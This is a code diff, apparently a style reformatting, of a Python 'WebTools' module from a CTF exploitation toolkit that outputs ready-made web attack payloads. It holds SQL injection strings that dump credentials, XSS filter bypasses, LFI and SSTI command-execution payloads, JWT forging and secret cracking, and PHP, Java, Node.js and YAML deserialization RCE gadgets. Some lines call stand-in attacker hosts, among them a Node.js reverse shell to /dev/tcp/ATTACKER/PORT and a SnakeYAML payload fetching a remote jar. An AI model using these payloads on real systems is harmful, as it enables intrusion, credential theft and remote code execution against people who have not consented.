@@ -5,16 +5,12 @@ Deserialization, and other web exploitation tools for CTF challenges
 """
 
 import base64
+import hmac
 import json
 import re
 import urllib.parse
-import hashlib
-import hmac
-import struct
-import zlib
-from typing import Optional, List, Dict, Union
 
-from ..utils.security import dangerous_operation, RiskLevel
+from ..utils.security import RiskLevel, dangerous_operation
 
 
 class WebTools:
@@ -96,7 +92,9 @@ class WebTools:
 
     @dangerous_operation(
         risk_level=RiskLevel.HIGH,
-        description="SQL injection payloads can be used to extract, modify, or delete database data"
+        description=(
+            "SQL injection payloads can be used to extract, modify, or delete database data"
+        ),
     )
     def sql_payloads(self, dbms: str = "mysql", technique: str = "union") -> str:
         """Generate SQL injection payloads"""
@@ -109,7 +107,10 @@ class WebTools:
                     "' UNION SELECT 1,2,3--",
                     "' UNION SELECT username,password,3 FROM users--",
                     "' UNION SELECT table_name,NULL,NULL FROM information_schema.tables--",
-                    "' UNION SELECT column_name,NULL,NULL FROM information_schema.columns WHERE table_name='users'--",
+                    (
+                        "' UNION SELECT column_name,NULL,NULL FROM information_schema.columns "
+                        "WHERE table_name='users'--"
+                    ),
                     "' UNION SELECT CONCAT(username,':',password),NULL,NULL FROM users--",
                     "1' ORDER BY 1--+",
                     "1' ORDER BY 5--+",
@@ -120,7 +121,10 @@ class WebTools:
                     "' UNION SELECT NULL,NULL,NULL--",
                     "' UNION SELECT version(),NULL,NULL--",
                     "' UNION SELECT table_name,NULL,NULL FROM information_schema.tables--",
-                    "' UNION SELECT column_name,NULL,NULL FROM information_schema.columns WHERE table_name='users'--",
+                    (
+                        "' UNION SELECT column_name,NULL,NULL FROM information_schema.columns "
+                        "WHERE table_name='users'--"
+                    ),
                 ],
                 "mssql": [
                     "' UNION SELECT NULL--",
@@ -139,16 +143,26 @@ class WebTools:
                 "mysql": [
                     "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version()),0x7e))--",
                     "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT version()),0x7e),1)--",
-                    "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT version()),FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.tables GROUP BY x)a)--",
+                    (
+                        "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT "
+                        "version()),FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.tables GROUP BY "
+                        "x)a)--"
+                    ),
                     "' AND EXP(~(SELECT * FROM (SELECT version())a))--",
                 ],
                 "postgresql": [
                     "' AND 1=CAST((SELECT version()) AS INT)--",
-                    "' AND 1=CAST((SELECT table_name FROM information_schema.tables LIMIT 1) AS INT)--",
+                    (
+                        "' AND 1=CAST((SELECT table_name FROM information_schema.tables LIMIT "
+                        "1) AS INT)--"
+                    ),
                 ],
                 "mssql": [
                     "' AND 1=CONVERT(INT,(SELECT @@version))--",
-                    "' AND 1=CONVERT(INT,(SELECT TOP 1 table_name FROM information_schema.tables))--",
+                    (
+                        "' AND 1=CONVERT(INT,(SELECT TOP 1 table_name FROM "
+                        "information_schema.tables))--"
+                    ),
                 ],
             },
             "blind": {
@@ -159,7 +173,10 @@ class WebTools:
                     "' AND (SELECT COUNT(*) FROM users)>0--",
                     "' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64--",
                     "' AND IF(1=1,SLEEP(0),0)--",
-                    "' AND IF(ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64,SLEEP(2),0)--",
+                    (
+                        "' AND IF(ASCII(SUBSTRING((SELECT password FROM users LIMIT "
+                        "1),1,1))>64,SLEEP(2),0)--"
+                    ),
                 ],
             },
             "time": {
@@ -190,26 +207,26 @@ class WebTools:
         for payload in technique_payloads[dbms]:
             result.append(payload)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === XSS ===
 
     @dangerous_operation(
         risk_level=RiskLevel.MEDIUM,
-        description="XSS payloads can be used to execute malicious JavaScript in victim browsers"
+        description="XSS payloads can be used to execute malicious JavaScript in victim browsers",
     )
     def xss_payloads(self, context: str = "html", bypass: bool = False) -> str:
         """Generate XSS payloads"""
         payloads = {
             "html": [
-                '<script>alert(1)</script>',
-                '<img src=x onerror=alert(1)>',
-                '<svg onload=alert(1)>',
-                '<body onload=alert(1)>',
+                "<script>alert(1)</script>",
+                "<img src=x onerror=alert(1)>",
+                "<svg onload=alert(1)>",
+                "<body onload=alert(1)>",
                 '<iframe src="javascript:alert(1)">',
-                '<marquee onstart=alert(1)>',
-                '<details open ontoggle=alert(1)>',
-                '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>',
+                "<marquee onstart=alert(1)>",
+                "<details open ontoggle=alert(1)>",
+                "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>",
             ],
             "attribute": [
                 '" onmouseover="alert(1)',
@@ -222,7 +239,7 @@ class WebTools:
                 "'-alert(1)-'",
                 '"-alert(1)-"',
                 "\\'-alert(1)//",
-                '</script><script>alert(1)</script>',
+                "</script><script>alert(1)</script>",
                 "';alert(1)//",
             ],
             "url": [
@@ -234,24 +251,24 @@ class WebTools:
 
         bypass_payloads = [
             # Case variations
-            '<ScRiPt>alert(1)</ScRiPt>',
-            '<IMG SRC=x OnErRoR=alert(1)>',
+            "<ScRiPt>alert(1)</ScRiPt>",
+            "<IMG SRC=x OnErRoR=alert(1)>",
             # Encoding
-            '<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>',
-            '<img src=x onerror=\\u0061lert(1)>',
+            "<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>",
+            "<img src=x onerror=\\u0061lert(1)>",
             # Tag breaking
-            '<<script>script>alert(1)//<</script>/script>',
-            '<scr<script>ipt>alert(1)</scr</script>ipt>',
+            "<<script>script>alert(1)//<</script>/script>",
+            "<scr<script>ipt>alert(1)</scr</script>ipt>",
             # NULL bytes
-            '<scr\\x00ipt>alert(1)</script>',
+            "<scr\\x00ipt>alert(1)</script>",
             # Double encoding
-            '%253Cscript%253Ealert(1)%253C%252Fscript%253E',
+            "%253Cscript%253Ealert(1)%253C%252Fscript%253E",
             # SVG
-            '<svg/onload=alert(1)>',
-            '<svg><script>alert&#40;1&#41;</script>',
+            "<svg/onload=alert(1)>",
+            "<svg><script>alert&#40;1&#41;</script>",
             # Event handlers
-            '<img src=1 onerror=alert`1`>',
-            '<img src=1 onerror=alert(String.fromCharCode(88,83,83))>',
+            "<img src=1 onerror=alert`1`>",
+            "<img src=1 onerror=alert(String.fromCharCode(88,83,83))>",
         ]
 
         if context not in payloads:
@@ -268,13 +285,16 @@ class WebTools:
             for payload in bypass_payloads:
                 result.append(payload)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === LFI/RFI ===
 
     @dangerous_operation(
         risk_level=RiskLevel.HIGH,
-        description="Local File Inclusion (LFI) can be used to read sensitive files and potentially achieve remote code execution"
+        description=(
+            "Local File Inclusion (LFI) can be used to read sensitive files and potentially "
+            "achieve remote code execution"
+        ),
     )
     def lfi_payloads(self, os: str = "linux", wrapper: bool = True) -> str:
         """Generate Local File Inclusion payloads"""
@@ -305,9 +325,7 @@ class WebTools:
             "C:\\xampp\\apache\\logs\\access.log",
         ]
 
-        traversal = [
-            "../" * i for i in range(1, 10)
-        ]
+        traversal = ["../" * i for i in range(1, 10)]
 
         php_wrappers = [
             "php://filter/convert.base64-encode/resource=",
@@ -344,13 +362,16 @@ class WebTools:
         result.append("  /etc/passwd%00")
         result.append("  /etc/passwd%00.jpg")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === SSTI ===
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="Server-Side Template Injection (SSTI) payloads can execute arbitrary code on the server"
+        description=(
+            "Server-Side Template Injection (SSTI) payloads can execute arbitrary code on the "
+            "server"
+        ),
     )
     def ssti_payloads(self, engine: str = "auto") -> str:
         """Generate Server-Side Template Injection payloads"""
@@ -371,7 +392,12 @@ class WebTools:
                 "{{''.__class__.__mro__[1].__subclasses__()}}",
                 "{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}",
                 "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
-                "{% for c in [].__class__.__base__.__subclasses__() %}{% if c.__name__=='catch_warnings' %}{{ c.__init__.__globals__['__builtins__'].eval(\"__import__('os').popen('id').read()\") }}{% endif %}{% endfor %}",
+                (
+                    "{% for c in [].__class__.__base__.__subclasses__() %}{% if "
+                    "c.__name__=='catch_warnings' %}{{ "
+                    "c.__init__.__globals__['__builtins__'].eval(\"__import__('os').popen('id')"
+                    '.read()") }}{% endif %}{% endfor %}'
+                ),
             ],
             "twig": [
                 "{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}",
@@ -379,8 +405,8 @@ class WebTools:
                 "{{app.request.server.all|join(',')}}",
             ],
             "freemarker": [
-                "${\"freemarker.template.utility.Execute\"?new()(\"id\")}",
-                "<#assign ex=\"freemarker.template.utility.Execute\"?new()> ${ ex(\"id\") }",
+                '${"freemarker.template.utility.Execute"?new()("id")}',
+                '<#assign ex="freemarker.template.utility.Execute"?new()> ${ ex("id") }',
             ],
             "velocity": [
                 "#set($x='')##\n#set($rt=$x.class.forName('java.lang.Runtime'))##\n#set($chr=$x.class.forName('java.lang.Character'))##\n#set($str=$x.class.forName('java.lang.String'))##\n#set($ex=$rt.getRuntime().exec('id'))##",
@@ -407,13 +433,13 @@ class WebTools:
                 for payload in pays:
                     result.append(f"  {payload}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === JWT ===
 
     def jwt_decode(self, token: str) -> str:
         """Decode and analyze JWT token"""
-        parts = token.split('.')
+        parts = token.split(".")
         if len(parts) != 3:
             return "Invalid JWT format (expected 3 parts separated by '.')"
 
@@ -421,12 +447,12 @@ class WebTools:
 
         try:
             # Decode header
-            header_padded = parts[0] + '=' * (-len(parts[0]) % 4)
+            header_padded = parts[0] + "=" * (-len(parts[0]) % 4)
             header = json.loads(base64.urlsafe_b64decode(header_padded))
             result.append(f"Header: {json.dumps(header, indent=2)}")
 
             # Decode payload
-            payload_padded = parts[1] + '=' * (-len(parts[1]) % 4)
+            payload_padded = parts[1] + "=" * (-len(parts[1]) % 4)
             payload = json.loads(base64.urlsafe_b64decode(payload_padded))
             result.append(f"\nPayload: {json.dumps(payload, indent=2)}")
 
@@ -437,15 +463,15 @@ class WebTools:
             result.append("\n" + "-" * 50)
             result.append("Security Analysis:")
 
-            if header.get('alg') == 'none':
+            if header.get("alg") == "none":
                 result.append("  [!] Algorithm 'none' - Token may be vulnerable!")
-            if header.get('alg') == 'HS256':
+            if header.get("alg") == "HS256":
                 result.append("  [*] HS256 - Try brute-forcing weak secrets")
-            if header.get('alg') in ['RS256', 'RS384', 'RS512']:
+            if header.get("alg") in ["RS256", "RS384", "RS512"]:
                 result.append("  [*] RSA algorithm - Try algorithm confusion attack")
 
             # Check for sensitive data
-            sensitive_keys = ['password', 'secret', 'key', 'token', 'admin', 'role']
+            sensitive_keys = ["password", "secret", "key", "token", "admin", "role"]
             for key in payload:
                 if any(s in key.lower() for s in sensitive_keys):
                     result.append(f"  [!] Potentially sensitive field: {key}")
@@ -453,32 +479,38 @@ class WebTools:
         except Exception as e:
             result.append(f"Decode error: {e}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
-    def jwt_forge(self, token: str, payload_changes: dict | None = None, attack: str = "none") -> str:
+    def jwt_forge(
+        self, token: str, payload_changes: dict | None = None, attack: str = "none"
+    ) -> str:
         """Forge JWT token with none algorithm or other attacks"""
-        parts = token.split('.')
+        parts = token.split(".")
         if len(parts) != 3:
             return "Invalid JWT format"
 
         try:
             # Decode original
-            header_padded = parts[0] + '=' * (-len(parts[0]) % 4)
+            header_padded = parts[0] + "=" * (-len(parts[0]) % 4)
             header = json.loads(base64.urlsafe_b64decode(header_padded))
 
-            payload_padded = parts[1] + '=' * (-len(parts[1]) % 4)
+            payload_padded = parts[1] + "=" * (-len(parts[1]) % 4)
             payload = json.loads(base64.urlsafe_b64decode(payload_padded))
 
             result = ["JWT Forging:", "-" * 50]
 
             if attack == "none":
                 # None algorithm attack
-                header['alg'] = 'none'
+                header["alg"] = "none"
                 if payload_changes:
                     payload.update(payload_changes)
 
-                new_header = base64.urlsafe_b64encode(json.dumps(header).encode()).decode().rstrip('=')
-                new_payload = base64.urlsafe_b64encode(json.dumps(payload).encode()).decode().rstrip('=')
+                new_header = (
+                    base64.urlsafe_b64encode(json.dumps(header).encode()).decode().rstrip("=")
+                )
+                new_payload = (
+                    base64.urlsafe_b64encode(json.dumps(payload).encode()).decode().rstrip("=")
+                )
 
                 forged_tokens = [
                     f"{new_header}.{new_payload}.",
@@ -492,9 +524,19 @@ class WebTools:
             elif attack == "weak_secret":
                 result.append("Common weak secrets to try:")
                 weak_secrets = [
-                    "secret", "password", "123456", "admin", "key",
-                    "private", "jwt", "token", "auth", "test",
-                    "supersecret", "changeme", "default"
+                    "secret",
+                    "password",
+                    "123456",
+                    "admin",
+                    "key",
+                    "private",
+                    "jwt",
+                    "token",
+                    "auth",
+                    "test",
+                    "supersecret",
+                    "changeme",
+                    "default",
                 ]
                 for s in weak_secrets:
                     result.append(f"  {s}")
@@ -507,49 +549,100 @@ class WebTools:
         except Exception as e:
             return f"Forge error: {e}"
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def jwt_crack(self, token: str = "", algorithm: str = "HS256") -> str:
         """Brute-force JWT secret against common weak secrets"""
         weak_secrets = [
-            "secret", "password", "123456", "admin", "key", "private",
-            "jwt", "token", "auth", "test", "supersecret", "changeme",
-            "default", "pass", "root", "toor", "guest", "login",
-            "qwerty", "letmein", "welcome", "shadow", "sunshine",
-            "password1", "password123", "abc123", "123456789",
-            "000000", "111111", "12345", "1234567", "12345678",
-            "qwerty123", "1q2w3e4r", "admin123", "passw0rd",
-            "iloveyou", "monkey", "dragon", "master", "access",
-            "mustang", "access14", "superman", "batman", "trustno1",
-            "gfhjkm", "qazwsx", "zxcvbn", "zxcvbnm", "!@#$%^&*",
-            "HS256-key", "RS256-key", "jwt-secret", "my-secret-key",
-            "your-256-bit-secret", "my_super_secret_key_123",
+            "secret",
+            "password",
+            "123456",
+            "admin",
+            "key",
+            "private",
+            "jwt",
+            "token",
+            "auth",
+            "test",
+            "supersecret",
+            "changeme",
+            "default",
+            "pass",
+            "root",
+            "toor",
+            "guest",
+            "login",
+            "qwerty",
+            "letmein",
+            "welcome",
+            "shadow",
+            "sunshine",
+            "password1",
+            "password123",
+            "abc123",
+            "123456789",
+            "000000",
+            "111111",
+            "12345",
+            "1234567",
+            "12345678",
+            "qwerty123",
+            "1q2w3e4r",
+            "admin123",
+            "passw0rd",
+            "iloveyou",
+            "monkey",
+            "dragon",
+            "master",
+            "access",
+            "mustang",
+            "access14",
+            "superman",
+            "batman",
+            "trustno1",
+            "gfhjkm",
+            "qazwsx",
+            "zxcvbn",
+            "zxcvbnm",
+            "!@#$%^&*",
+            "HS256-key",
+            "RS256-key",
+            "jwt-secret",
+            "my-secret-key",
+            "your-256-bit-secret",
+            "my_super_secret_key_123",
         ]
 
         result = ["JWT Secret Cracking:", "-" * 50]
         result.append(f"Algorithm: {algorithm}")
 
         # If token provided, actually attempt to crack it
-        if token and token.count('.') == 2:
-            parts = token.split('.')
+        if token and token.count(".") == 2:
+            parts = token.split(".")
             signing_input = f"{parts[0]}.{parts[1]}".encode()
             target_sig = parts[2]
 
             alg_map = {
-                "HS256": "sha256", "HS384": "sha384", "HS512": "sha512",
+                "HS256": "sha256",
+                "HS384": "sha384",
+                "HS512": "sha512",
             }
             hash_name = alg_map.get(algorithm)
             if not hash_name:
                 result.append(f"Cannot crack {algorithm} — only HMAC algorithms supported")
-                return '\n'.join(result)
+                return "\n".join(result)
 
             result.append(f"Trying {len(weak_secrets)} common secrets...")
             found = None
             tried = 0
             for secret in weak_secrets:
-                sig = base64.urlsafe_b64encode(
-                    hmac.new(secret.encode(), signing_input, hash_name).digest()
-                ).decode().rstrip('=')
+                sig = (
+                    base64.urlsafe_b64encode(
+                        hmac.new(secret.encode(), signing_input, hash_name).digest()
+                    )
+                    .decode()
+                    .rstrip("=")
+                )
                 tried += 1
                 if sig == target_sig:
                     found = secret
@@ -557,7 +650,7 @@ class WebTools:
 
             if found:
                 result.append(f"\n[!] SECRET FOUND: '{found}'  (tried {tried} secrets)")
-                result.append(f"    Use this to forge tokens via jwt_forge()")
+                result.append("    Use this to forge tokens via jwt_forge()")
             else:
                 result.append(f"\n[-] No match in {tried} common secrets")
                 result.append("    Try a larger wordlist with:")
@@ -570,7 +663,7 @@ class WebTools:
                 result.append(f"  {s}")
             result.append("\nProvide a token to auto-crack: jwt_crack(token='ey...')")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def jwt_attacks(self, attack_type: str = "all") -> str:
         """JWT attack techniques and payloads"""
@@ -578,7 +671,7 @@ class WebTools:
             "none_algorithm": {
                 "description": "Change algorithm to 'none' to skip signature verification",
                 "header": '{"alg":"none","typ":"JWT"}',
-                "note": "Try: alg='none', 'None', 'NONE', 'nOnE'"
+                "note": "Try: alg='none', 'None', 'NONE', 'nOnE'",
             },
             "algorithm_confusion": {
                 "description": "Change RS256 to HS256, use public key as HMAC secret",
@@ -586,16 +679,16 @@ class WebTools:
                     "1. Get the public key (from /jwt/public or certificate)",
                     "2. Change header alg from RS256 to HS256",
                     "3. Sign with public key as HMAC secret",
-                    "4. Send forged token"
+                    "4. Send forged token",
                 ],
-                "python_code": '''
+                "python_code": """
 import jwt
 import base64
 
 public_key = open('public.pem').read()
 payload = {"user": "admin"}
 token = jwt.encode(payload, public_key, algorithm='HS256')
-'''
+""",
             },
             "kid_injection": {
                 "description": "Inject path/SQL into 'kid' header parameter",
@@ -604,15 +697,15 @@ token = jwt.encode(payload, public_key, algorithm='HS256')
                     '{"alg":"HS256","typ":"JWT","kid":"path/to/file"}',
                     '{"alg":"HS256","typ":"JWT","kid":"key\' UNION SELECT \'secret\'--"}',
                     '{"alg":"HS256","typ":"JWT","kid":"key|/etc/passwd"}',
-                ]
+                ],
             },
             "jku_spoofing": {
                 "description": "Point jku (JWK Set URL) to attacker-controlled server",
-                "header": '{"alg":"RS256","typ":"JWT","jku":"https://attacker.com/.well-known/jwks.json"}'
+                "header": '{"alg":"RS256","typ":"JWT","jku":"https://attacker.com/.well-known/jwks.json"}',
             },
             "x5u_spoofing": {
                 "description": "Point x5u (X.509 URL) to attacker-controlled certificate",
-                "header": '{"alg":"RS256","typ":"JWT","x5u":"https://attacker.com/cert.pem"}'
+                "header": '{"alg":"RS256","typ":"JWT","x5u":"https://attacker.com/cert.pem"}',
             },
             "exp_bypass": {
                 "description": "Modify/remove expiration claim",
@@ -620,8 +713,8 @@ token = jwt.encode(payload, public_key, algorithm='HS256')
                     "Remove 'exp' claim entirely",
                     "Set 'exp' to far future timestamp",
                     "Set 'exp' to negative value",
-                ]
-            }
+                ],
+            },
         }
 
         result = ["JWT Attack Techniques:", "-" * 50]
@@ -631,29 +724,30 @@ token = jwt.encode(payload, public_key, algorithm='HS256')
                 result.append(f"\n=== {attack_name.upper()} ===")
                 result.append(f"Description: {info['description']}")
 
-                if 'header' in info:
+                if "header" in info:
                     result.append(f"Header: {info['header']}")
-                if 'payloads' in info:
+                if "payloads" in info:
                     result.append("Payloads:")
-                    for p in info['payloads']:
+                    for p in info["payloads"]:
                         result.append(f"  {p}")
-                if 'steps' in info:
+                if "steps" in info:
                     result.append("Steps:")
-                    for s in info['steps']:
+                    for s in info["steps"]:
                         result.append(f"  {s}")
-                if 'techniques' in info:
+                if "techniques" in info:
                     result.append("Techniques:")
-                    for t in info['techniques']:
+                    for t in info["techniques"]:
                         result.append(f"  - {t}")
-                if 'python_code' in info:
+                if "python_code" in info:
                     result.append(f"Python code:{info['python_code']}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Deserialization ===
 
     def php_serialize(self, data: dict) -> str:
         """Generate PHP serialized payload"""
+
         # Simple PHP serialization for common types
         def serialize_value(val):
             if val is None:
@@ -667,10 +761,10 @@ token = jwt.encode(payload, public_key, algorithm='HS256')
             elif isinstance(val, str):
                 return f's:{len(val)}:"{val}";'
             elif isinstance(val, list):
-                items = ''.join(f"i:{i};{serialize_value(v)}" for i, v in enumerate(val))
+                items = "".join(f"i:{i};{serialize_value(v)}" for i, v in enumerate(val))
                 return f"a:{len(val)}:{{{items}}}"
             elif isinstance(val, dict):
-                items = ''.join(f"{serialize_value(k)}{serialize_value(v)}" for k, v in val.items())
+                items = "".join(f"{serialize_value(k)}{serialize_value(v)}" for k, v in val.items())
                 return f"a:{len(val)}:{{{items}}}"
             return "N;"
 
@@ -679,7 +773,7 @@ token = jwt.encode(payload, public_key, algorithm='HS256')
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="Python pickle deserialization can execute arbitrary code (RCE)"
+        description="Python pickle deserialization can execute arbitrary code (RCE)",
     )
     def pickle_payload(self) -> str:
         """Generate Python pickle RCE payload templates"""
@@ -717,18 +811,23 @@ print(payload)
             result.append(f"\n--- Payload Template {i} ---")
             result.append(p)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="PHP unserialize exploits can lead to remote code execution through gadget chains"
+        description=(
+            "PHP unserialize exploits can lead to remote code execution through gadget chains"
+        ),
     )
     def php_unserialize_exploit(self, gadget: str = "all") -> str:
         """PHP unserialize exploits with common gadget chains"""
         gadgets = {
             "phar": {
-                "description": "PHAR deserialization (file:// or phar://) - works even with is_file, file_exists",
-                "payload": '''<?php
+                "description": (
+                    "PHAR deserialization (file:// or phar://) - works even with is_file, "
+                    "file_exists"
+                ),
+                "payload": """<?php
 class Exploit {
     public $cmd = "id";
     function __destruct() {
@@ -747,24 +846,34 @@ $phar->stopBuffering();
 
 // Trigger: phar://exploit.phar/test.txt
 // Or: phar://exploit.phar
-?>'''
+?>""",
             },
             "laravel": {
                 "description": "Laravel POP chain gadget",
-                "payload": '''O:40:"Illuminate\\Broadcasting\\PendingBroadcast":2:{s:9:"\\x00*\\x00events";O:28:"Illuminate\\Events\\Dispatcher":1:{s:12:"\\x00*\\x00listeners";a:1:{s:2:"id";a:1:{i:0;s:6:"system";}}}s:8:"\\x00*\\x00event";s:2:"id";}'''
+                "payload": (
+                    """O:40:"Illuminate\\Broadcasting\\PendingBroadcast":2:{s:9:"""
+                    """"\\x00*\\x00events";O:28:"Illuminate\\Events\\Dispatcher":1:{s:12:"""
+                    """"\\x00*\\x00listeners";a:1:{s:2:"id";a:1:{i:0;s:6:"system";}}}s:8:"""
+                    """"\\x00*\\x00event";s:2:"id";}"""
+                ),
             },
             "symfony": {
                 "description": "Symfony process gadget",
-                "payload": '''O:36:"Symfony\\Component\\Process\\Process":3:{s:45:"\\x00Symfony\\Component\\Process\\Process\\x00callback";s:6:"system";s:50:"\\x00Symfony\\Component\\Process\\Process\\x00commandline";s:2:"id";s:45:"\\x00Symfony\\Component\\Process\\Process\\x00cwd";N;}'''
+                "payload": (
+                    """O:36:"Symfony\\Component\\Process\\Process":3:{s:45:"""
+                    """"\\x00Symfony\\Component\\Process\\Process\\x00callback";s:6:"system";"""
+                    """s:50:"\\x00Symfony\\Component\\Process\\Process\\x00commandline";s:2:"""
+                    """"id";s:45:"\\x00Symfony\\Component\\Process\\Process\\x00cwd";N;}"""
+                ),
             },
             "magento": {
                 "description": "Magento Webshop POP chain",
-                "note": "Use PHPGGC: phpggc Magento/FW1 <file> <content>"
+                "note": "Use PHPGGC: phpggc Magento/FW1 <file> <content>",
             },
             "wordpress": {
                 "description": "WordPress POP chain (PHPMailer)",
-                "note": "Use PHPGGC: phpggc WordPress/PHPMailer/RCE1 <cmd>"
-            }
+                "note": "Use PHPGGC: phpggc WordPress/PHPMailer/RCE1 <cmd>",
+            },
         }
 
         result = ["PHP Unserialize Exploits:", "-" * 50]
@@ -775,20 +884,23 @@ $phar->stopBuffering();
             if gadget == "all" or gadget == name:
                 result.append(f"=== {name.upper()} ===")
                 result.append(f"Description: {info['description']}")
-                if 'payload' in info:
+                if "payload" in info:
                     result.append(f"Payload:\n{info['payload']}")
-                if 'note' in info:
+                if "note" in info:
                     result.append(f"Note: {info['note']}")
                 result.append("")
 
         result.append("Common magic methods exploited:")
         result.append("  __destruct(), __wakeup(), __toString(), __call()")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="Java deserialization can lead to remote code execution through gadget chains like ysoserial"
+        description=(
+            "Java deserialization can lead to remote code execution through gadget chains like "
+            "ysoserial"
+        ),
     )
     def java_deserialize(self, gadget: str = "all") -> str:
         """Java deserialization payloads and tools"""
@@ -796,28 +908,28 @@ $phar->stopBuffering();
             "commons_collections": {
                 "description": "Apache Commons Collections gadget chain",
                 "ysoserial": "java -jar ysoserial.jar CommonsCollections1 'id'",
-                "signature": "ac ed 00 05 (serialized Java object header)"
+                "signature": "ac ed 00 05 (serialized Java object header)",
             },
             "commons_beanutils": {
                 "description": "Apache Commons BeanUtils gadget chain",
-                "ysoserial": "java -jar ysoserial.jar CommonsBeanutils1 'id'"
+                "ysoserial": "java -jar ysoserial.jar CommonsBeanutils1 'id'",
             },
             "spring": {
                 "description": "Spring Framework gadget chain",
-                "ysoserial": "java -jar ysoserial.jar Spring1 'id'"
+                "ysoserial": "java -jar ysoserial.jar Spring1 'id'",
             },
             "jdk7u21": {
                 "description": "JDK7u21 native gadget (no external libs)",
-                "ysoserial": "java -jar ysoserial.jar Jdk7u21 'id'"
+                "ysoserial": "java -jar ysoserial.jar Jdk7u21 'id'",
             },
             "jrmp": {
                 "description": "JRMP client gadget for two-stage attack",
-                "ysoserial": "java -jar ysoserial.jar JRMPClient 'attacker:1099'"
+                "ysoserial": "java -jar ysoserial.jar JRMPClient 'attacker:1099'",
             },
             "dns_lookup": {
                 "description": "URLDNS - safe DNS lookup for testing",
-                "ysoserial": "java -jar ysoserial.jar URLDNS 'http://attacker.com'"
-            }
+                "ysoserial": "java -jar ysoserial.jar URLDNS 'http://attacker.com'",
+            },
         }
 
         result = ["Java Deserialization Payloads:", "-" * 50]
@@ -841,28 +953,35 @@ $phar->stopBuffering();
         result.append("  - SerializationDumper: Analyze serialized objects")
         result.append("  - GadgetProbe: Identify remote classpath")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="Node.js deserialization can execute arbitrary code (RCE)"
+        description="Node.js deserialization can execute arbitrary code (RCE)",
     )
     def nodejs_deserialize(self) -> str:
         """Node.js deserialization payloads"""
         payloads = {
             "node-serialize": {
                 "description": "node-serialize RCE via IIFE",
-                "payload": '''{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id',function(error,stdout,stderr){console.log(stdout)})}()"}''',
-                "one_liner": """{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id')}()"}"""
+                "payload": (
+                    """{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id',"""
+                    """function(error,stdout,stderr){console.log(stdout)})}()"}"""
+                ),
+                "one_liner": (
+                    """{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id')}()"}"""
+                ),
             },
             "serialize-to-js": {
                 "description": "serialize-to-js RCE",
-                "payload": '''{"__proto__":{"polluted":"yes"}}'''
+                "payload": """{"__proto__":{"polluted":"yes"}}""",
             },
             "funcster": {
                 "description": "funcster module RCE",
-                "payload": '''{"__js_function":"function(){require('child_process').exec('id')}()"}'''
-            }
+                "payload": (
+                    """{"__js_function":"function(){require('child_process').exec('id')}()"}"""
+                ),
+            },
         }
 
         result = ["Node.js Deserialization Payloads:", "-" * 50]
@@ -872,18 +991,23 @@ $phar->stopBuffering();
             result.append(f"=== {name} ===")
             result.append(f"Description: {info['description']}")
             result.append(f"Payload: {info['payload']}")
-            if 'one_liner' in info:
+            if "one_liner" in info:
                 result.append(f"One-liner: {info['one_liner']}")
             result.append("")
 
         result.append("Reverse shell payload:")
-        result.append('''{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('bash -c \\"bash -i >& /dev/tcp/ATTACKER/PORT 0>&1\\"')}()"}''')
+        result.append(
+            (
+                """{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('bash -c """
+                """\\"bash -i >& /dev/tcp/ATTACKER/PORT 0>&1\\"')}()"}"""
+            )
+        )
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="YAML deserialization can execute arbitrary code (RCE)"
+        description="YAML deserialization can execute arbitrary code (RCE)",
     )
     def yaml_deserialize(self, library: str = "all") -> str:
         """YAML deserialization payloads"""
@@ -891,26 +1015,36 @@ $phar->stopBuffering();
             "pyyaml": {
                 "description": "PyYAML unsafe load RCE",
                 "payloads": [
-                    '''!!python/object/apply:os.system ["id"]''',
-                    '''!!python/object/apply:subprocess.check_output [["id"]]''',
-                    '''!!python/object/new:subprocess.check_output [["id"]]''',
-                    '''!!python/object/apply:os.popen ["id"]''',
-                ]
+                    """!!python/object/apply:os.system ["id"]""",
+                    """!!python/object/apply:subprocess.check_output [["id"]]""",
+                    """!!python/object/new:subprocess.check_output [["id"]]""",
+                    """!!python/object/apply:os.popen ["id"]""",
+                ],
             },
             "snakeyaml": {
                 "description": "SnakeYAML (Java) RCE",
                 "payloads": [
-                    '''!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://attacker/exploit.jar"]]]]''',
